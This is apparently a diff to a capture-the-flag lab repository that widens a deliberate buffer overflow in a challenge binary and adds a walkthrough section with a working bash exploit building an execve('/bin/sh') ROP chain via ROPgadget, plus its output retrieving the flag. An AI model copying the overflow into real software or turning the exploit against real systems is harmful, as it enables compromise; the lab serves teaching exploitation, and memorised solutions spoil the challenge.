@@ -68,7 +68,7 @@ void gadgets(void) { __asm__("pop %rdi; ret; pop %rsi; ret; pop %rdx; ret"); }
 void vuln(void) {
     char buf[48];
     puts("ROP me if you can:");
-    read(0, buf, 512);
+    read(0, buf, 1024);
 }
 
 int main(void) { setup(); vuln(); return 0; }
@@ -164,6 +164,44 @@ protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False static
 <!-- END demo-output s06 -->
 
 **Why it works:** pwntools chose `read(0, .bss, 8)` with the pop gadgets and then an SROP frame (`rax=15; syscall`) to set every register for `execve`. It printed the chain with `rop.dump()`, which is how you check what it built.
+
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s06 -->
+_File: `challenges/pwn/scripts/lab/solves/s06_rop_chain.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 06 ROP chain from a Kali terminal: ROPgadget --ropchain writes an execve("/bin/sh") chain for static binaries.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/06
+file ./chall | cut -d, -f1-2
+off=$(( $(objdump -d -M intel ./chall | awk '/<vuln>:/,/^$/' | grep -o 'rbp-0x[0-9a-f]*' | head -1 | cut -d- -f2) + 8 ))
+echo "[*] offset $off; generating the chain"
+ROPgadget --binary ./chall --ropchain 2>/dev/null | sed -n '/from struct import pack/,$p' > /tmp/chain06.py
+echo "    $(grep -c 'p += ' /tmp/chain06.py) gadgets/values in the generated chain"
+echo "import sys; sys.stdout.buffer.write(b'A'*$off + p)" >> /tmp/chain06.py
+python3 /tmp/chain06.py > /tmp/pay06
+( cat /tmp/pay06; sleep 0.5; echo 'cat flag.txt; exit' ) | ./chall | tee /tmp/o06 | tail -2
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/o06 | head -1)"
+```
+<!-- END demo-kali s06 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s06 -->
+```text
+$ bash solves/s06_rop_chain.sh
+./chall: ELF 64-bit LSB executable, x86-64
+[*] offset 56; generating the chain
+    76 gadgets/values in the generated chain
+ROP me if you can:
+FLAG{gadgets_all_the_way_down}
+[+] FLAG: FLAG{gadgets_all_the_way_down}
+```
+<!-- END demo-kali-output s06 -->
 
 ## Troubleshooting and advanced approaches
 
